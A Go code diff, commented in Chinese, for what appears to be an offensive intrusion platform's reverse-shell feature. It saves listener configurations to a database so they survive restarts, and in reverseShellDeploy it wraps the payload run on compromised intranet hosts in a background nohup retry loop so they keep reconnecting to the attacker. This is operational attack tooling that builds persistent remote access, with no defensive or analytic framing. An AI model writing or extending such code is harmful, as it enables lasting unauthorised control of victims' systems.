@@ -3,6 +3,7 @@ package server
 import (
 	"context"
 	"errors"
+	"log"
 	"net/http"
 	"strings"
 	"time"
@@ -90,8 +91,24 @@ func (s *Server) createReverseShell(w http.ResponseWriter, r *http.Request) {
 		return
 	}
 
-	l, err := reverseShells.start(bindHost, req.CallbackPort, string(kind))
+	// 先落配置拿 ID，再 bind：ID 必须在 bind 之前确定，因为内存监听器要用 DB 的
+	// ID（启动恢复时两边要对得上）。bind 失败就把刚写的行删掉，不留「配置在、
+	// 实际没监听」的假状态。
+	var sessionRef *int64
+	if req.SessionID > 0 {
+		v := req.SessionID
+		sessionRef = &v
+	}
+	row, err := pg.CreateReverseShellListener(sessionRef, bindHost, req.CallbackPort, callbackHost, string(kind))
 	if err != nil {
+		writeErr(w, 400, "保存监听器配置失败："+err.Error())
+		return
+	}
+	l, err := reverseShells.startWithID(row.ID, bindHost, req.CallbackPort, string(kind))
+	if err != nil {
+		if _, derr := pg.DeleteReverseShellListener(row.ID); derr != nil {
+			log.Printf("[reverse-shell] 回滚监听器配置 #%d 失败: %v", row.ID, derr)
+		}
 		writeErr(w, 400, err.Error())
 		return
 	}
@@ -103,8 +120,7 @@ func (s *Server) createReverseShell(w http.ResponseWriter, r *http.Request) {
 			Command: cmd,
 			Why:     why,
 		},
-		// 监听器是进程态资源：平台重启后它就没了，但目标上的载荷可能还在跑。
-		"note": "监听器只在本进程存活期间有效；平台重启后需要重新创建并再次投递载荷",
+		"note": "监听器配置已持久化：平台重启后会重新监听该端口，目标端载荷带重试循环会自动回连",
 	}
 
 	if req.Deploy && req.SessionID > 0 {
@@ -157,7 +173,12 @@ func (s *Server) reverseShellDeploy(ctx context.Context, pg *db.DB, sessionID in
 	}
 	// nohup + 后台 + 立刻返回：反弹 shell 连上后由监听器接管，这条命令本身
 	// 不应该阻塞会话。
-	cmd := "nohup sh -c " + shQuote(payload) + " </dev/null >/dev/null 2>&1 & echo JW_RS_PID:$!"
+	//
+	// payload 外面包一层重试循环（wrapReverseShellRetry）：一次性回连命令连不上
+	// 就退出，平台重启时监听器消失、目标上的载荷早就没了。包成循环后，平台恢复
+	// 监听后目标会自己连回来，不需要重新投递。
+	loop := wrapReverseShellRetry(payload)
+	cmd := "nohup sh -c " + shQuote(loop) + " </dev/null >/dev/null 2>&1 & echo JW_RS_PID:$!"
 	out := s.intranetExec(ctx, pg, sess, cmd, 30*time.Second)
 	if out.IsError {
 		return out.Output, errors.New("投递失败：" + strings.TrimSpace(out.Output))
@@ -238,9 +259,18 @@ func (s *Server) deleteReverseShell(w http.ResponseWriter, r *http.Request) {
 		writeErr(w, 400, "无效的监听器 ID")
 		return
 	}
+	pg := s.pg(w)
+	if pg == nil {
+		return
+	}
 	if !reverseShells.remove(id) {
 		writeErr(w, 404, "监听器不存在或已关闭")
 		return
+	}
+	// 内存监听器关掉后同步删配置行，否则下次重启它会「复活」，
+	// 重新占住端口等待一个早就不存在的载荷。
+	if _, err := pg.DeleteReverseShellListener(id); err != nil {
+		log.Printf("[reverse-shell] 删除监听器配置 #%d 失败（内存监听器已关闭）: %v", id, err)
 	}
 	writeJSON(w, 200, map[string]any{"closed": true})
 }
